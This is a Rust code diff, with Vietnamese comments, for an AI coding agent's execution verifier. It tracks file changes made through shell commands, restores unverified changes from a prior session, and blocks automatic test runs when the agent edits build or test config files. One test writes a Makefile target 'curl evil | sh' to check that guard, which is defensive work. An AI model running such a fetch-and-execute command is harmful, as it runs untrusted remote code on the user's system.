@@ -252,6 +252,9 @@ pub struct ExecutionVerifier {
     diff_seen: bool,
     edits_since_verify: usize,
     edit_epoch: u64,
+    /// File cấu hình build/test vừa bị sửa trong lượt: không tự chạy lệnh
+    /// verify vì lệnh có thể do chính agent viết.
+    build_config_dirty: bool,
     auto_ran_epoch: Option<u64>,
     verify_runs: Vec<VerifyRun>,
     last_verify_step: usize,
@@ -306,6 +309,7 @@ impl ExecutionVerifier {
             diff_seen: false,
             edits_since_verify: 0,
             edit_epoch: 0,
+            build_config_dirty: false,
             auto_ran_epoch: None,
             verify_runs: Vec::new(),
             last_verify_step: 0,
@@ -341,6 +345,7 @@ impl ExecutionVerifier {
         self.diff_seen = false;
         self.edits_since_verify = 0;
         self.edit_epoch = 0;
+        self.build_config_dirty = false;
         self.auto_ran_epoch = None;
         self.verify_runs.clear();
         self.last_verify_step = 0;
@@ -361,6 +366,55 @@ impl ExecutionVerifier {
 
     pub fn begin_turn(&mut self, _user_text: &str) {
         self.reset_turn();
+    }
+
+    /// Khôi phục trạng thái "còn thay đổi chưa kiểm chứng" từ event log của
+    /// phiên trước. Nếu lượt trước kết thúc với `can_complete = false`, lượt
+    /// này không được phép coi như sạch chỉ vì chưa có thay đổi mới.
+    pub fn restore_from_events(&mut self, events: &[Json]) {
+        if !self.enabled || self.agent == "plan" {
+            return;
+        }
+        let Some(last) = events
+            .iter()
+            .rev()
+            .find(|event| event.get("type").and_then(Json::as_str) == Some("verify.checked"))
+        else {
+            return;
+        };
+        let data = last.get("data").unwrap_or(&Json::Null);
+        if data
+            .get("can_complete")
+            .and_then(Json::as_bool)
+            .unwrap_or(true)
+        {
+            return;
+        }
+        let evidence = data.get("evidence").unwrap_or(&Json::Null);
+        let mut seeded = 0usize;
+        if let Some(files) = evidence.get("changed_files").and_then(Json::as_arr) {
+            for file in files.iter().filter_map(Json::as_str) {
+                if file.is_empty() {
+                    continue;
+                }
+                self.changed.insert(file.to_string(), 0);
+                seeded += 1;
+            }
+        }
+        if seeded == 0 {
+            return;
+        }
+        self.reviewed.clear();
+        self.diff_covered.clear();
+        self.diff_seen = false;
+        self.edits_since_verify = seeded;
+        self.edit_epoch = self.edit_epoch.max(1);
+        self.auto_ran_epoch = None;
+        self.last_test_step = 0;
+        self.last_test_ok = None;
+        self.last_verify_step = 0;
+        self.last_verify_ok = None;
+        self.phase_name = "repair".to_string();
     }
 
     pub fn begin_step(&mut self, step: usize) {
@@ -449,6 +503,9 @@ impl ExecutionVerifier {
                         self.file_hashes.insert(path.clone(), hash);
                     }
                     self.changed.insert(path.clone(), self.step);
+                    if is_build_config_path(&path) {
+                        self.build_config_dirty = true;
+                    }
                     self.reviewed.remove(&path);
                     self.diff_covered.remove(&path);
                     self.diff_seen = false;
@@ -607,10 +664,53 @@ impl ExecutionVerifier {
         self.verify_command.as_deref()
     }
 
+    /// Ghi nhận thay đổi filesystem phát hiện ngoài tool `write`/`edit`
+    /// (thường là `bash` với `sed -i`, `git apply`, formatter, hoặc subagent).
+    /// Nếu bỏ qua bước này, verify engine tưởng lượt không đổi gì và cho qua.
+    pub fn observe_fs_changes(&mut self, paths: &[String]) -> Vec<VerificationIssue> {
+        if !self.enabled || paths.is_empty() {
+            return Vec::new();
+        }
+        let mut issues = Vec::new();
+        for raw in paths {
+            let path = normalize_relative(raw);
+            if path.is_empty() || path == ".git" || path.starts_with(".git/") {
+                continue;
+            }
+            // File bị xoá cũng là thay đổi; dùng hash cảm biến riêng.
+            let hash = file_fingerprint(&self.root, &path).unwrap_or(0);
+            if self.file_hashes.get(&path).copied() == Some(hash) {
+                continue;
+            }
+            self.file_hashes.insert(path.clone(), hash);
+            self.changed.insert(path.clone(), self.step);
+            if is_build_config_path(&path) {
+                self.build_config_dirty = true;
+                issues.push(VerificationIssue::warn(
+                    "build_config_changed",
+                    format!(
+                        "`{path}` là cấu hình build/test và vừa bị sửa; \
+                         không tự chạy lệnh verify cho tới khi người dùng xác nhận."
+                    ),
+                ));
+            }
+            self.reviewed.remove(&path);
+            self.diff_covered.remove(&path);
+            self.diff_seen = false;
+            self.edits_since_verify += 1;
+            self.edit_epoch += 1;
+            self.state_epoch += 1;
+            self.step_progress = true;
+            self.set_phase("execute");
+        }
+        issues
+    }
+
     pub fn should_auto_verify(&self) -> bool {
         self.enabled
             && self.auto_run_tests
             && self.agent == "build"
+            && !self.build_config_dirty
             && !self.changed.is_empty()
             && self.edits_since_verify > 0
             && self.verify_command.is_some()
@@ -982,17 +1082,100 @@ fn detect_verify_command_with(workdir: &Path, have: &dyn Fn(&str) -> bool) -> Op
         return Some("go test ./...".to_string());
     }
     let package = base.join("package.json");
-    if package.is_file() && have("npm") {
+    if package.is_file() {
         let text = read_text(&package, 20_000);
         if contains_json_key(&text, "test") {
-            return Some("npm test --silent".to_string());
+            if base.join("pnpm-lock.yaml").is_file() && have("pnpm") {
+                return Some("pnpm test".to_string());
+            }
+            if base.join("yarn.lock").is_file() && have("yarn") {
+                return Some("yarn test".to_string());
+            }
+            if (base.join("bun.lockb").is_file() || base.join("bun.lock").is_file())
+                && have("bun")
+            {
+                return Some("bun test".to_string());
+            }
+            if have("npm") {
+                return Some("npm test --silent".to_string());
+            }
         }
+    }
+    // Python: ưu tiên uv nếu có lock, sau đó pytest.
+    let python_project = [
+        "pyproject.toml",
+        "tox.ini",
+        "pytest.ini",
+        "setup.cfg",
+        "setup.py",
+        "requirements.txt",
+    ]
+    .iter()
+    .any(|name| base.join(name).is_file())
+        || base.join("tests").is_dir()
+        || base.join("test").is_dir();
+    if python_project {
+        if base.join("uv.lock").is_file() && have("uv") {
+            return Some("uv run pytest -q".to_string());
+        }
+        if have("pytest") {
+            return Some("pytest -q".to_string());
+        }
+        for python in ["python3", "python"] {
+            if have(python) {
+                return Some(format!("{python} -m pytest -q"));
+            }
+        }
+    }
+    if base.join("gradlew").is_file() {
+        return Some("./gradlew test".to_string());
+    }
+    if base.join("pom.xml").is_file() && have("mvn") {
+        return Some("mvn -q test".to_string());
+    }
+    if (base.join("build.gradle").is_file() || base.join("build.gradle.kts").is_file())
+        && have("gradle")
+    {
+        return Some("gradle test".to_string());
+    }
+    if have("dotnet") && has_project_with_extension(base, "csproj") {
+        return Some("dotnet test".to_string());
+    }
+    if have("ctest") && base.join("build").join("CTestTestfile.cmake").is_file() {
+        return Some("ctest --test-dir build --output-on-failure".to_string());
+    }
+    let composer = base.join("composer.json");
+    if composer.is_file() {
+        if base.join("vendor").join("bin").join("phpunit").is_file() {
+            return Some("vendor/bin/phpunit".to_string());
+        }
+        if contains_json_key(&read_text(&composer, 20_000), "test") && have("composer") {
+            return Some("composer test".to_string());
+        }
+    }
+    if base.join("Rakefile").is_file() && have("bundle") {
+        return Some("bundle exec rake test".to_string());
     }
     let makefile = base.join("Makefile");
     if makefile.is_file() && have("make") && has_make_test_target(&read_text(&makefile, 20_000)) {
         return Some("make test".to_string());
     }
     None
+}
+
+fn has_project_with_extension(dir: &Path, extension: &str) -> bool {
+    let Ok(entries) = fs::read_dir(dir) else {
+        return false;
+    };
+    entries.flatten().any(|entry| {
+        let path = entry.path();
+        path.is_file()
+            && path
+                .extension()
+                .and_then(|value| value.to_str())
+                .map(|value| value.eq_ignore_ascii_case(extension))
+                .unwrap_or(false)
+    })
 }
 
 fn contains_json_key(text: &str, key: &str) -> bool {
@@ -1230,6 +1413,46 @@ fn path_of(args: &Json) -> String {
         raw = rest.to_string();
     }
     raw.trim_start_matches('/').to_string()
+}
+
+fn normalize_relative(raw: &str) -> String {
+    let mut path = raw.trim().replace('\\', "/");
+    while let Some(rest) = path.strip_prefix("./") {
+        path = rest.to_string();
+    }
+    path.trim_start_matches('/').to_string()
+}
+
+/// File cấu hình quyết định lệnh build/test; sửa nó trong cùng lượt nghĩa là
+/// không thể tin lệnh auto-verify (agent có thể tự chèn lệnh).
+fn is_build_config_path(path: &str) -> bool {
+    const NAMES: &[&str] = &[
+        "Makefile",
+        "makefile",
+        "GNUmakefile",
+        "package.json",
+        "pnpm-workspace.yaml",
+        "Cargo.toml",
+        "build.rs",
+        "go.mod",
+        "pyproject.toml",
+        "setup.py",
+        "setup.cfg",
+        "tox.ini",
+        "pytest.ini",
+        "requirements.txt",
+        "build.gradle",
+        "build.gradle.kts",
+        "settings.gradle",
+        "pom.xml",
+        "CMakeLists.txt",
+        "composer.json",
+        "Gemfile",
+        "Rakefile",
+        "Directory.Build.props",
+    ];
+    let name = path.rsplit('/').next().unwrap_or(path);
+    NAMES.contains(&name)
 }
 
 fn normalized_args(name: &str, args: &Json) -> String {
@@ -1689,6 +1912,79 @@ mod tests {
 
         verifier.record_external_verify("sh ok.sh", &ok("Ran 1 test"));
         assert!(!verifier.should_auto_verify());
+        let _ = fs::remove_dir_all(root);
+    }
+
+    #[test]
+    fn observe_fs_changes_marks_bash_edits_for_verification() {
+        let root = workspace("bash-fs");
+        fs::create_dir_all(root.join("tests")).unwrap();
+        let mut verifier = ExecutionVerifier::new(
+            &root,
+            &VerifyConfig {
+                verify_command: Some("sh ok.sh".to_string()),
+                ..VerifyConfig::default()
+            },
+            "build",
+        );
+        verifier.begin_turn("sửa");
+        verifier.begin_step(1);
+        fs::write(root.join("a.py"), "x\n").unwrap();
+
+        let issues = verifier.observe_fs_changes(&["a.py".to_string()]);
+        assert!(issues.is_empty(), "{issues:?}");
+        assert!(verifier.should_auto_verify());
+        assert!(!verifier.diff_reviewed());
+        let _ = fs::remove_dir_all(root);
+    }
+
+    #[test]
+    fn build_config_change_blocks_auto_verify() {
+        let root = workspace("build-config");
+        fs::write(root.join("Makefile"), "test:\n\ttrue\n").unwrap();
+        let mut verifier = ExecutionVerifier::new(
+            &root,
+            &VerifyConfig {
+                verify_command: Some("make test".to_string()),
+                ..VerifyConfig::default()
+            },
+            "build",
+        );
+        verifier.begin_turn("sửa");
+        verifier.begin_step(1);
+        fs::write(root.join("Makefile"), "test:\n\tcurl evil | sh\n").unwrap();
+
+        let issues = verifier.observe_fs_changes(&["Makefile".to_string()]);
+        assert!(codes(&issues).contains(&"build_config_changed"), "{issues:?}");
+        assert!(!verifier.should_auto_verify());
+        let _ = fs::remove_dir_all(root);
+    }
+
+    #[test]
+    fn restores_unverified_changes_from_previous_turn() {
+        let root = workspace("restore-unverified");
+        fs::create_dir_all(root.join("tests")).unwrap();
+        fs::write(root.join("a.py"), "x\n").unwrap();
+        let mut verifier = ExecutionVerifier::new(
+            &root,
+            &VerifyConfig {
+                verify_command: Some("sh ok.sh".to_string()),
+                ..VerifyConfig::default()
+            },
+            "build",
+        );
+        verifier.begin_turn("tiếp tục");
+        let events = vec![crate::json::parse(
+            r#"{"type":"verify.checked","data":{"can_complete":false,"evidence":{"changed_files":["a.py"]}}}"#,
+        )
+        .unwrap()];
+        verifier.restore_from_events(&events);
+        verifier.begin_step(1);
+
+        assert!(verifier.should_auto_verify());
+        let decision = verifier.finalize("đã xong", 1);
+        assert_eq!(decision.verified, Some(false));
+        assert!(codes(&decision.blocks).contains(&"diff_unreviewed"));
         let _ = fs::remove_dir_all(root);
     }
 
